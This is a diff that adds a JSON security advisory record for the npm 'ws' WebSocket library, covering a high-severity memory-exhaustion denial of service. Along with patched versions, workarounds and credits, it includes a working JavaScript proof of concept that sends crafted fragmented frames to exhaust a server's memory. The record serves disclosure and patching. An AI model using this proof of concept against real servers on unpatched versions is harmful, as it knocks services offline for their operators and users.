@@ -1,0 +1,95 @@
+{
+  "Severity": "HIGH",
+  "UpdatedAt": "2026-12-30T21:10:54Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "ws"
+  },
+  "Advisory": {
+    "DatabaseId": 566388,
+    "Id": "GSA_kwCzR0hTQS1yeDI4LWMyNGgteDIzNM4ACKR0",
+    "GhsaId": "GHSA-rx28-c24h-x234",
+    "References": [
+      {
+        "Url": "https://github.com/websockets/ws/security/advisories/GHSA-rx28-c24h-x234"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-162253"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/2ae4ecea981b9e9be2c9e09aee87876878b08663"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/31df89f3af335bf9aab5e93e01d953fd34a34992"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/323423bb1101a2eeb50c16aec46ce1487f4d590a"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/57a187f6d09e28849df57193ae3b607fea1958a8"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/5.2.9"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/6.2.8"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/7.5.15"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/8.23.2"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-rx28-c24h-x234"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-rx28-c24h-x234"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-162253"
+      }
+    ],
+    "Description": "### Impact\n\nA peer can send an incomplete message in fragments and force the other peer to retain a larger backing buffer for each fragment, of which only a few bytes count toward `maxPayload`, keeping those buffers alive until the message completes or memory is exhausted.\n\n### Proof of concept\n\n```js\nimport http from 'node:http';\nimport { WebSocketServer } from 'ws';\n\nconst maxFragments = 16 * 1024;\n\nconst wss = new WebSocketServer({\n  maxPayload: maxFragments,\n  maxFragments,\n  port: 0\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n\n  let pongCount = 0;\n\n  ws.on('pong', function () {\n    if (++pongCount === 500 * maxFragments) {\n      setInterval(function () {\n        console.log(\n          'ArrayBuffer memory usage (MiB): %d',\n          Math.round(process.memoryUsage().arrayBuffers / 1048576)\n        );\n      }, 1000);\n    }\n  });\n});\n\nwss.on('listening', function () {\n  const request = http.request({\n    port: wss.address().port,\n    headers: {\n      Connection: 'Upgrade',\n      Upgrade: 'websocket',\n      'Sec-WebSocket-Key': 'dGhlIHNhbXBsZSBub25jZQ==',\n      'Sec-WebSocket-Version': 13\n    }\n  });\n\n  request.on('upgrade', function (response, socket) {\n    const pong = Buffer.concat([\n      Buffer.from('8afd00000000', 'hex'),\n      Buffer.alloc(125)\n    ]);\n    const pongs = new Array(500).fill(pong);\n\n    // Chunks made of a 1-byte non-final fragment followed by 500 pongs, so\n    // that the fragment is a view into a buffer of about 64 KiB.\n    const firstChunk = Buffer.concat([\n      Buffer.from('02810000000061', 'hex'),\n      ...pongs\n    ]);\n    const nextChunk = Buffer.concat([\n      Buffer.from('00810000000061', 'hex'),\n      ...pongs\n    ]);\n\n    let i = 0;\n\n    function write() {\n      while (i \u003c maxFragments) {\n        const chunk = i++ === 0 ? firstChunk : nextChunk;\n        if (!socket.write(chunk)) break;\n      }\n    }\n\n    socket.on('drain', write);\n    write();\n  });\n\n  request.end();\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.2 (https://github.com/websockets/ws/commit/31df89f3af335bf9aab5e93e01d953fd34a34992) and backported to ws@7.5.15 (https://github.com/websockets/ws/commit/57a187f6d09e28849df57193ae3b607fea1958a8), ws@6.2.8 (https://github.com/websockets/ws/commit/323423bb1101a2eeb50c16aec46ce1487f4d590a), and ws@5.2.9 (https://github.com/websockets/ws/commit/2ae4ecea981b9e9be2c9e09aee87876878b08663).\n\n### Workarounds\n\nUse the `maxFragments` option when possible to limit message fragmentation. Do not set it to `0`, as this removes the limit entirely.\n\n### Credits\n\nThe vulnerability was responsibly disclosed by:\n\n- [陳昱昇（YuSheng Chen)](https://github.com/samuel871211)\n- [Chris Purcell (L3Digital LLC)](https://github.com/chrisdpurcell)",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-30T21:10:48Z",
+    "Severity": "HIGH",
+    "Summary": "ws: Memory exhaustion DoS via retained backing buffers",
+    "UpdatedAt": "2026-12-30T21:10:54Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 7.5,
+      "VectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "8.23.2"
+      },
+      "VulnerableVersionRange": "\u003e= 8.0.0, \u003c 8.23.2"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "7.5.15"
+      },
+      "VulnerableVersionRange": "\u003e= 7.0.0, \u003c 7.5.15"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "6.2.8"
+      },
+      "VulnerableVersionRange": "\u003e= 6.0.0, \u003c 6.2.8"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "5.2.9"
+      },
+      "VulnerableVersionRange": "\u003c 5.2.9"
+    }
+  ]
+}
